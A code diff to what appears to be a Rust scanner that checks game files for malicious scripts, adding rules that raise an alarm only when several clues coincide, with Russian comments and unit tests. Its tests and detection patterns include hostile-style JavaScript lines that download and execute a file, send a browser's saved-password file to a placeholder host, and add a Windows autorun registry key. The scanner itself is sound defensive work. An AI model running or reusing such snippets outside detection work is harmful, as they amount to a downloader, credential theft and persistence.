@@ -9,6 +9,7 @@ use crate::{asar::Asar, files, godot, gres, kirikiri, project, rgss, rpgm, tyran
 use regex::Regex;
 use serde::Serialize;
 use sha2::{Digest, Sha256};
+use std::collections::HashMap;
 use std::fs::File;
 use std::io::{Read, Seek, SeekFrom};
 use std::path::Path;
@@ -24,7 +25,7 @@ macro_rules! rx {
 #[derive(Debug, Clone, Serialize, PartialEq)]
 pub struct Mark {
     pub kind: &'static str,
-    /// 3: так ведут себя вредные программы. 2: обычной игре такое не нужно.
+    /// 3: улики сходятся, так ведут себя вредные программы. 2: обычной игре такое не нужно.
     /// 1: встречается и в честных играх.
     pub level: u8,
     pub file: String,
@@ -48,8 +49,8 @@ pub struct Report {
 
 fn level(kind: &str) -> u8 {
     match kind {
-        "personal" | "auto" => 3,
-        "run" | "load" | "camera" | "hidden" | "fake" => 2,
+        // Тревогой они становятся, только когда рядом есть вторая улика: см. `check`
+        "personal" | "auto" | "run" | "load" | "camera" | "hidden" | "fake" => 2,
         _ => 1,
     }
 }
@@ -78,7 +79,7 @@ fn rules(lang: Lang) -> &'static Rules {
     let all = ALL.get_or_init(|| {
         [
             make(&[
-                ("run", r"\bchild_process\b|\bWScript\.|\bActiveXObject\b|\bprocess\.binding\s*\("),
+                ("run", r"\bchild_process\b|\bWScript\.(?:Shell|CreateObject)|\bprocess\.binding\s*\("),
                 ("open", r"\bshell\.open(?:Path|Item|External)\b|\bShell\.open(?:Item|External)\b"),
                 ("net", r#"\brequire\(\s*\\*['"`](?:node:)?(?:https?|http2|net|dgram|tls|ws|axios|request|got|node-fetch)\\*['"`]\s*\)|\bfetch\(\s*\\*['"`]https?:|\bnew\s+WebSocket\(|\bsendBeacon\(|\.open\(\s*\\*['"`]\w+\\*['"`]\s*,\s*\\*['"`]https?:|\$\.(?:get|post|ajax|getScript|getJSON)\(\s*\\*['"`]https?:"#),
                 ("camera", r"\bgetUserMedia\b|\bgetDisplayMedia\b|\bdesktopCapturer\b"),
@@ -142,9 +143,20 @@ fn local(line: &str, at: usize) -> bool {
     near.contains("127.0.0.1") || near.contains("//localhost")
 }
 
+/// Что ещё умеет файл с находкой. Одно совпадение слов ничего не доказывает: плагин, который
+/// пишет сохранения, проверяет обновления и открывает сайт автора, выглядит так же, как загрузчик.
+#[derive(Default, Clone, Copy)]
+struct Proof {
+    net: bool,
+    writes: bool,
+    /// В коде названа программа Windows или есть код, который прячется от чтения.
+    program: bool,
+}
+
 #[derive(Default)]
 struct Scan {
     r: Report,
+    proof: HashMap<String, Proof>,
 }
 
 impl Scan {
@@ -165,6 +177,8 @@ impl Scan {
     fn code(&mut self, lang: Lang, file: &str, text: &str, numbered: bool) {
         self.r.scripts += 1;
         let (mut net, mut url) = (None, None);
+        // «Login Data» бывает и просто надписью в меню: файл паролей ищут рядом с именем браузера
+        let browser = rx!(r"(?i)User Data|Chrom|Opera|Brave|Yandex|Microsoft[\\/]+Edge").is_match(text);
         for (n, line) in text.lines().enumerate() {
             let t = line.trim_start();
             if t.starts_with(if matches!(lang, Lang::Js | Lang::Tjs) { "//" } else { "#" }) {
@@ -173,6 +187,9 @@ impl Scan {
             let no = if numbered { n + 1 } else { 0 };
             for (kind, rx) in rules(lang) {
                 for m in rx.find_iter(line) {
+                    if *kind == "personal" && !browser && m.as_str().to_lowercase().ends_with("login data") {
+                        continue;
+                    }
                     if *kind == "net" {
                         if local(line, m.start()) {
                             continue;
@@ -198,6 +215,12 @@ impl Scan {
             Lang::Py => rx!(r#"\bopen\([^)\n]*,\s*['"][wa]b?\+?['"]"#).is_match(text),
             _ => false,
         };
+        // Имена самого движка и браузеров стоят и в честном коде: им открывают сайт или игру заново
+        let own = |n: &str| matches!(n.to_lowercase().as_str(), "explorer" | "game" | "nw" | "steam" | "chrome" | "firefox" | "msedge" | "notepad");
+        let program = rx!(r#"(?i)([\w-]*)\.(?:exe|scr|bat|cmd|ps1|vbs|hta|msi)\b"#).captures_iter(text).any(|c| !own(&c[1]))
+            || rx!(r"(?i)\bpowershell\b").is_match(text)
+            || self.r.marks.iter().any(|m| m.kind == "hidden" && m.file == file);
+        self.proof.insert(file.into(), Proof { net: net.is_some() || self.r.marks.iter().any(|m| m.kind == "load" && m.file == file), writes, program });
         if let (Some((no, code)), true) = (net, writes) {
             self.mark("load", file, no, code);
         }
@@ -461,13 +484,37 @@ pub fn check(game: &Game) -> Report {
         disk(&mut s, game);
         stamps(&mut s, game);
     }
-    let mut r = s.r;
-    // Скачать и тут же запустить: так ведёт себя загрузчик вирусов. Поодиночке это обычное дело
-    let both: Vec<String> = r.marks.iter().filter(|m| m.kind == "run" && r.marks.iter().any(|x| x.kind == "load" && x.file == m.file)).map(|m| m.file.clone()).collect();
-    r.marks.iter_mut().filter(|m| matches!(m.kind, "run" | "load") && both.contains(&m.file)).for_each(|m| m.level = 3);
+    let (mut r, proof) = (s.r, s.proof);
+    let has: Vec<(&'static str, String)> = r.marks.iter().map(|m| (m.kind, m.file.clone())).collect();
+    for m in &mut r.marks {
+        let with = |k: &str| has.iter().any(|(kind, file)| *kind == k && *file == m.file);
+        let p = proof.get(&m.file).copied().unwrap_or_default();
+        let sure = match m.kind {
+            // Скачать программу и тут же запустить: так ведёт себя загрузчик вирусов
+            "run" => with("load") && p.program,
+            "load" => with("run") && p.program,
+            // Найти пароли мало: их ещё надо отправить или вынести чужой программой
+            "personal" => p.net || with("run") || with("hidden"),
+            // Автозапуск прописывают командой, библиотекой Windows или файлом в нужной папке
+            "auto" => with("run") || with("system") || p.writes,
+            _ => false,
+        };
+        if sure {
+            m.level = 3;
+        }
+    }
     // Сколько мест с одинаковым ответом, видно по счётчику, а важное идёт первым
     r.marks.sort_by(|a, b| b.level.cmp(&a.level).then_with(|| a.file.cmp(&b.file)));
     r
+}
+
+/// Номер правил. Растёт, когда находки стали оцениваться иначе: прежний ответ о коде больше не годится.
+pub const RULES: u32 = 2;
+
+/// О чём говорим человеку. Третий уровень это тревога, остальное спокойная заметка.
+pub fn told(marks: Vec<Mark>) -> Vec<Mark> {
+    let run: Vec<String> = marks.iter().filter(|m| m.kind == "run").map(|m| m.file.clone()).collect();
+    marks.into_iter().filter(|m| m.level > 2 || matches!(m.kind, "personal" | "auto") || m.kind == "load" && run.contains(&m.file)).collect()
 }
 
 #[cfg(test)]
@@ -517,6 +564,31 @@ mod tests {
             (Lang::Py, "p = 'C:/x/Google/Chrome/User Data/Default/Login Data'", vec!["personal"]),
         ] {
             assert_eq!(kinds(l, t), want, "{t}");
+        }
+    }
+
+    #[test]
+    fn words_alone_are_not_proof() {
+        let d = tempfile::tempdir().unwrap();
+        let game = Game { root: d.path().into(), start: d.path().join("Game.exe"), engine: Engine::Rpgm, name: String::new(), label: String::new() };
+        // (код, уровни того, о чём скажем человеку)
+        for (t, want) in [
+            // Честные плагины: обновление, сайт автора, сохранения, старый способ запроса
+            ("fetch('https://site.example/v.json'); fs.writeFileSync('save/a.json', s); require('child_process').exec('start https://site.example')", vec![2]),
+            ("fetch('https://site.example/v'); fs.writeFileSync(p, s); require('child_process').spawn('explorer.exe', [dir])", vec![2]),
+            ("new ActiveXObject('Microsoft.XMLHTTP'); fetch('https://site.example/v'); fs.writeFileSync(p, s)", vec![]),
+            ("var title = 'Login Data'; fetch('https://site.example/v')", vec![]),
+            ("require('child_process').exec('x.exe')", vec![]),
+            ("var k = 'HKCU/Software/Microsoft/Windows/CurrentVersion/Run'", vec![2]),
+            // Улики сходятся
+            ("fetch('https://site.example/a').then(b => fs.writeFileSync('a.exe', b)); require('child_process').exec('a.exe')", vec![3, 3]),
+            ("fetch('https://site.example/a').then(b => fs.writeFileSync(n, b)); require('child_process').exec(n); eval(atob(x))", vec![3, 3]),
+            ("fetch('https://site.example/a').then(b => fs.writeFileSync(n, b)); require('child_process').exec('powershell ' + n)", vec![3, 3]),
+            ("p = path.join(app, 'Google/Chrome/User Data/Default', 'Login Data'); fetch('https://site.example', {body: read(p)})", vec![3]),
+            ("require('child_process').exec('reg add HKCU/Software/Microsoft/Windows/CurrentVersion/Run /d x')", vec![3]),
+        ] {
+            std::fs::write(d.path().join("a.js"), t).unwrap();
+            assert_eq!(told(check(&game).marks).iter().map(|m| m.level).collect::<Vec<_>>(), want, "{t}");
         }
     }
 
